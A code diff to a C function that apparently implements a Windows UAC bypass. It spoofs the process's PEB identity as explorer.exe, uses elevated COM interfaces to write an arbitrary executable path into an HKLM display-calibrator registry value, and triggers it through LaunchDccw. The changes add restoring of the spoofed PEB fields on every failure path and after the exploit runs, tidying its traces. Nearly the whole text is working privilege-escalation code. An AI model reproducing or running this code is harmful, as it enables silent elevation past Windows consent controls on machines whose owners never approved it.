@@ -96,6 +96,12 @@ int InvokeCalibratorElevation(const wchar_t* exePath) {
     }
     wExe[pLen] = L'\0';
 
+    UNICODE_STRING origImagePath = peb->ProcessParameters->ImagePathName;
+    UNICODE_STRING origCommandLine = peb->ProcessParameters->CommandLine;
+    PLDR_DATA_TABLE_ENTRY pSpoofed = NULL;
+    UNICODE_STRING origFullDllName = {0};
+    UNICODE_STRING origBaseDllName = {0};
+
     InitUnicodeString(&peb->ProcessParameters->ImagePathName, chExpl);
     InitUnicodeString(&peb->ProcessParameters->CommandLine, chExpl);
 
@@ -118,8 +124,11 @@ int InvokeCalibratorElevation(const wchar_t* exePath) {
             }
 
             if (s1[i] == L'\0' && s2[i] == L'\0') {
-                InitUnicodeString(&pEntry->FullDllName, chExpl);
+                pSpoofed = pEntry;
+                origFullDllName = pEntry->FullDllName;
                 UNICODE_STRING* pBase = (UNICODE_STRING*)&pEntry->Reserved4[0];
+                origBaseDllName = *pBase;
+                InitUnicodeString(&pEntry->FullDllName, chExpl);
                 InitUnicodeString(pBase, explorer_exe);
             }
         }
@@ -169,8 +178,20 @@ int InvokeCalibratorElevation(const wchar_t* exePath) {
     pMoniker->lpVtbl->Release(pMoniker);
     pBindCtx->lpVtbl->Release(pBindCtx);
     
-    if (FAILED(hrObj))
+    if (FAILED(hrObj)) {
+        peb->ProcessParameters->ImagePathName = origImagePath;
+        peb->ProcessParameters->CommandLine = origCommandLine;
+
+        if (pSpoofed) {
+            pSpoofed->FullDllName = origFullDllName;
+            UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
+            *pBase = origBaseDllName;
+        }
+
+        CoUninitialize();
+
         return FALSE;
+    }
     
     IBindCtx* pBindCtx2 = NULL;
     IMoniker* pMoniker2 = NULL;
@@ -196,19 +217,52 @@ int InvokeCalibratorElevation(const wchar_t* exePath) {
     pMoniker2->lpVtbl->Release(pMoniker2);
     pBindCtx2->lpVtbl->Release(pBindCtx2);
     
-    if (FAILED(hrObj2))
+    if (FAILED(hrObj2)) {
+        peb->ProcessParameters->ImagePathName = origImagePath;
+        peb->ProcessParameters->CommandLine = origCommandLine;
+
+        if (pSpoofed) {
+            pSpoofed->FullDllName = origFullDllName;
+            UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
+            *pBase = origBaseDllName;
+        }
+
+        CoUninitialize();
+
         return FALSE;
+    }
 
     HRESULT hrReg = CMLuaUtil->lpVtbl->SetRegistryStringValue(CMLuaUtil, HKEY_LOCAL_MACHINE, regpath, calibrator, exePath);
 
-    if (FAILED(hrReg))
+    if (FAILED(hrReg)) {
+        peb->ProcessParameters->ImagePathName = origImagePath;
+        peb->ProcessParameters->CommandLine = origCommandLine;
+
+        if (pSpoofed) {
+            pSpoofed->FullDllName = origFullDllName;
+            UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
+            *pBase = origBaseDllName;
+        }
+
+        CoUninitialize();
+
         return false;
+    }
 
     HRESULT hrColor = ColorDataProxy->lpVtbl->LaunchDccw(ColorDataProxy, 0);
     ColorDataProxy->lpVtbl->Release(ColorDataProxy);
 
     CMLuaUtil->lpVtbl->SetRegistryStringValue(CMLuaUtil, HKEY_LOCAL_MACHINE, regpath, calibrator, original); // Cleanup
     CMLuaUtil->lpVtbl->Release(CMLuaUtil);
+
+    peb->ProcessParameters->ImagePathName = origImagePath;
+    peb->ProcessParameters->CommandLine = origCommandLine;
+
+    if (pSpoofed) {
+        pSpoofed->FullDllName = origFullDllName;
+        UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
+        *pBase = origBaseDllName;
+    }
 
     CoUninitialize();
 
